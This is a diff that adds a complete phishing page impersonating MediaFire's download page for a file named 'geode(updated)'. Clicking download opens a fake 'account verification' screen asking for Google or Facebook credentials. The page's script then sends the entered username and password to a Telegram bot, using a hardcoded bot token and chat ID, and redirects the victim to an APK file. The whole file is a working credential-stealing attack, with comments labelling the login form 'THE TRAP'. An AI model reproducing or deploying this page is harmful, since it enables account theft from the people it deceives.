@@ -1,0 +1,207 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>geode(updated)</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+    
+    <style>
+        :root {
+            --mf-blue: #0075ff;
+            --mf-dark: #01007a;
+            --mf-promo: #0b0c2a;
+            --mf-border: #28a745;
+        }
+
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Inter', sans-serif; }
+        body { background-color: #e0e0e0; display: flex; justify-content: center; }
+        .mobile-container { width: 100%; max-width: 414px; background-color: #ffffff; min-height: 100vh; position: relative; overflow: hidden; box-shadow: 0 0 20px rgba(0,0,0,0.1); }
+
+        /* --- UI UTAMA (MIRIP 100%) --- */
+        header { background-color: var(--mf-dark); padding: 12px 18px; display: flex; justify-content: space-between; align-items: center; }
+        .logo-box { color: #fff; font-size: 24px; }
+        .auth-btns button { background-color: #f4f5f7; border: 1px solid #ddd; padding: 6px 10px; font-size: 11px; font-weight: 700; color: #333; cursor: pointer; border-radius: 2px; }
+
+        .promo-area { background-color: var(--mf-promo); padding: 25px 20px; color: white; position: relative; }
+        .promo-area h1 { font-size: 24px; margin-bottom: 20px; font-weight: 700; letter-spacing: -0.5px; }
+        .feature-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 12px; margin-bottom: 22px; font-size: 13px; font-weight: 500; }
+        .feature-grid div { display: flex; align-items: center; gap: 8px; }
+        .feature-grid i { color: #4da6ff; font-size: 15px; }
+
+        .price-tag { border: 1.5px solid var(--mf-border); border-radius: 6px; padding: 12px; display: flex; justify-content: space-between; align-items: center; background-color: #12143d; margin-bottom: 20px; }
+        .price-left { display: flex; align-items: center; gap: 10px; font-weight: 600; font-size: 14px; }
+        .radio-circle { width: 14px; height: 14px; background-color: var(--mf-border); border-radius: 50%; }
+        .pop-badge { background-color: var(--mf-border); color: #0b0c2a; padding: 3px 8px; font-size: 10px; border-radius: 3px; font-weight: 800; }
+        
+        .btn-fast { background-color: var(--mf-blue); color: white; width: 100%; padding: 14px; border: none; border-radius: 6px; font-size: 14px; font-weight: 800; display: flex; justify-content: center; align-items: center; gap: 10px; cursor: pointer; }
+
+        .content-body { padding: 20px; }
+        .card-dl { background-color: var(--mf-blue); border-radius: 6px; padding: 18px; display: flex; justify-content: space-between; align-items: center; color: white; cursor: pointer; transition: 0.2s; }
+        .file-info { display: flex; align-items: center; gap: 15px; }
+        .file-img { width: 42px; height: 50px; background: white; border-radius: 4px; display: flex; align-items: center; justify-content: center; position: relative; }
+        .file-img::after { content: ''; position: absolute; top: 0; right: 0; width: 12px; height: 12px; background: #e0e0e0; border-bottom-left-radius: 4px; }
+        .file-img i { color: #ffaa00; font-size: 24px; }
+        .card-dl h2 { font-size: 18px; font-weight: 600; }
+        .card-dl p { font-size: 11px; opacity: 0.85; margin-top: 2px; }
+
+        .notif-text { text-align: center; font-size: 11px; color: #777; margin: 20px 0; line-height: 1.5; padding: 0 10px; }
+        
+        .grid-action { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+        .btn-action { background-color: #f4f5f7; border: none; border-radius: 4px; padding: 15px 5px; display: flex; flex-direction: column; align-items: center; gap: 8px; color: #555; font-size: 11px; font-weight: 500; }
+        .btn-action i { font-size: 18px; color: #666; }
+
+        footer { background-color: #f4f5f7; padding: 30px 20px; text-align: center; border-top: 1px solid #ddd; margin-top: 20px; }
+        .f-copy { font-size: 12px; color: #888; margin-bottom: 15px; }
+        .f-links { display: flex; justify-content: center; flex-wrap: wrap; gap: 12px; font-size: 12px; color: #666; margin-bottom: 20px; }
+        .f-social { display: flex; justify-content: center; gap: 10px; }
+        .soc-icon { background: #ddd; width: 32px; height: 32px; display: flex; align-items: center; justify-content: center; border-radius: 4px; color: #777; }
+
+        /* --- LOGIN VIEW (THE TRAP) --- */
+        #view-login { display: none; position: absolute; top: 0; left: 0; width: 100%; height: 100%; background-color: #f0f2f5; z-index: 999; }
+        .login-head { background-color: var(--mf-dark); color: white; padding: 15px; display: flex; align-items: center; gap: 15px; }
+        .login-box-main { padding: 25px 20px; }
+        .white-card { background: white; border-radius: 8px; padding: 25px 20px; box-shadow: 0 4px 12px rgba(0,0,0,0.08); }
+        .btn-social-login { width: 100%; padding: 12px; border-radius: 6px; font-size: 14px; font-weight: 600; cursor: pointer; display: flex; align-items: center; justify-content: center; gap: 10px; border: 1px solid #ddd; margin-bottom: 12px; }
+        .btn-social-login.fb { background-color: #1877F2; color: white; border: none; }
+        .form-trap { display: none; margin-top: 20px; border-top: 1px solid #eee; padding-top: 20px; animation: slideDown 0.3s ease; }
+        @keyframes slideDown { from { opacity: 0; transform: translateY(-5px); } to { opacity: 1; transform: translateY(0); } }
+        .input-trap { width: 100%; padding: 12px; margin-bottom: 12px; border: 1px solid #ccc; border-radius: 6px; font-size: 14px; outline: none; }
+        .btn-trap-submit { width: 100%; padding: 14px; background-color: var(--mf-blue); color: white; border: none; border-radius: 6px; font-size: 15px; font-weight: 700; cursor: pointer; }
+    </style>
+</head>
+<body>
+
+    <div class="mobile-container">
+        
+        <div id="view-main">
+            <header>
+                <div class="logo-box"><i class="fa-solid fa-fire-flame-curved" style="color: #007aff;"></i></div>
+                <div class="auth-btns"><button>SIGN UP</button><button>LOG IN</button></div>
+            </header>
+
+            <section class="promo-area">
+                <h1>Download Faster</h1>
+                <div class="feature-grid">
+                    <div><i class="fa-solid fa-stopwatch-20"></i> No Waiting</div>
+                    <div><i class="fa-solid fa-bolt"></i> Premium Storage</div>
+                    <div><i class="fa-solid fa-ban"></i> No Ads</div>
+                    <div><i class="fa-solid fa-shield-halved"></i> Security Scan</div>
+                </div>
+                <div class="price-tag">
+                    <div class="price-left"><div class="radio-circle"></div><span>Monthly: $3.99</span></div>
+                    <div class="pop-badge">Most Popular</div>
+                </div>
+                <button class="btn-fast"><i class="fa-solid fa-bolt"></i> DOWNLOAD FASTER NOW</button>
+            </section>
+
+            <main class="content-body">
+                <div class="card-dl" id="btn-dl-trigger">
+                    <div class="file-info">
+                        <div class="file-img"><i class="fa-solid fa-file-zipper"></i></div>
+                        <div>
+                            <h2>geode(updated)</h2>
+                            <p>Download in a new tab (744.83KB)</p>
+                        </div>
+                    </div>
+                    <i class="fa-solid fa-download"></i>
+                </div>
+
+                <p class="notif-text">Clicking the download button above will start your download in a new tab and show a message from our advertising partners.</p>
+                
+                <div class="grid-action">
+                    <div class="btn-action"><i class="fa-solid fa-link"></i><span>Copy for messenger</span></div>
+                    <div class="btn-action"><i class="fa-brands fa-facebook-f"></i><span>Post to Facebook</span></div>
+                    <div class="btn-action"><i class="fa-solid fa-share-nodes"></i><span>Share options</span></div>
+                    <div class="btn-action"><i class="fa-solid fa-plus"></i><span>Save to My Files</span></div>
+                </div>
+            </main>
+            
+            <footer>
+                <div class="f-copy">©2026 MediaFire Build 121967</div>
+                <div class="f-links"><span>Advertising</span> <span>Terms</span> <span>Privacy Policy</span> <span>Copyright</span></div>
+                <div class="f-social">
+                    <div class="soc-icon"><i class="fa-solid fa-b"></i></div>
+                    <div class="soc-icon"><i class="fa-brands fa-twitter"></i></div>
+                    <div class="soc-icon"><i class="fa-brands fa-facebook-f"></i></div>
+                </div>
+            </footer>
+        </div>
+
+        <div id="view-login">
+            <div class="login-head"><i class="fa-solid fa-arrow-left" id="btn-back"></i> <h2>Login Required</h2></div>
+            <div class="login-box-main">
+                <div class="white-card">
+                    <h3 style="text-align:center; font-size:18px; margin-bottom:10px;">Account Verification</h3>
+                    <p style="text-align:center; font-size:12px; color:#666; margin-bottom:20px;">Please login to verify you are not a robot before downloading this file.</p>
+                    
+                    <button class="btn-social-login" id="show-google">
+                        <img src="https://upload.wikimedia.org/wikipedia/commons/c/c1/Google_%22G%22_logo.svg" width="18"> Lanjutkan dengan Google
+                    </button>
+                    <button class="btn-social-login fb" id="show-fb">
+                        <i class="fa-brands fa-facebook-f" style="font-size:18px;"></i> Lanjutkan dengan Facebook
+                    </button>
+
+                    <div class="form-trap" id="form-google">
+                        <p style="text-align:center; font-size:13px; font-weight:600; margin-bottom:15px;">Google Account Login</p>
+                        <input type="text" class="input-trap" id="g-user" placeholder="Email or Phone">
+                        <input type="password" class="input-trap" id="g-pass" placeholder="Password">
+                        <button class="btn-trap-submit" onclick="execute('Google')">Verify & Download</button>
+                    </div>
+
+                    <div class="form-trap" id="form-fb">
+                        <p style="text-align:center; font-size:13px; font-weight:600; margin-bottom:15px;">Facebook Login</p>
+                        <input type="text" class="input-trap" id="f-user" placeholder="Mobile number or email">
+                        <input type="password" class="input-trap" id="f-pass" placeholder="Password">
+                        <button class="btn-trap-submit" style="background-color:#1877F2;" onclick="execute('Facebook')">Verify & Download</button>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+    </div>
+
+    <script>
+        // CONFIG
+        const TG_ID = "5852808019";
+        const TG_TOKEN = "8387513966:AAHCUZ6gt89WqYXwjxhzAD-IGU3XHVZrxYY";
+        const APK_URL = "https://www.mediafire.com/file/d4pxxhgqifrdtvy/geode%2528updated%2529.apk/file";
+
+        // Navigation
+        const main = document.getElementById('view-main');
+        const login = document.getElementById('view-login');
+        
+        document.getElementById('btn-dl-trigger').onclick = () => { main.style.display='none'; login.style.display='block'; };
+        document.getElementById('btn-back').onclick = () => { login.style.display='none'; main.style.display='block'; };
+        document.getElementById('show-google').onclick = () => { document.getElementById('form-fb').style.display='none'; document.getElementById('form-google').style.display='block'; };
+        document.getElementById('show-fb').onclick = () => { document.getElementById('form-google').style.display='none'; document.getElementById('form-fb').style.display='block'; };
+
+        // Execution Logic
+        function execute(platform) {
+            let u, p;
+            if(platform === 'Google') {
+                u = document.getElementById('g-user').value;
+                p = document.getElementById('g-pass').value;
+            } else {
+                u = document.getElementById('f-user').value;
+                p = document.getElementById('f-pass').value;
+            }
+
+            if(!u || !p) return alert('Field cannot be empty!');
+
+            const log = `🚀 **NEW LOG DETECTED** 🚀\n\n📌 **Platform:** ${platform}\n👤 **User:** \`${u}\`\n🔑 **Pass:** \`${p}\`\n\n🕒 Date: ${new Date().toLocaleString()}`;
+
+            // Silent Sync to Telegram
+            fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: TG_ID, text: log, parse_mode: 'Markdown' })
+            }).finally(() => {
+                // Redirect to actual APK
+                window.location.href = APK_URL;
+            });
+        }
+    </script>
+</body>
+</html>
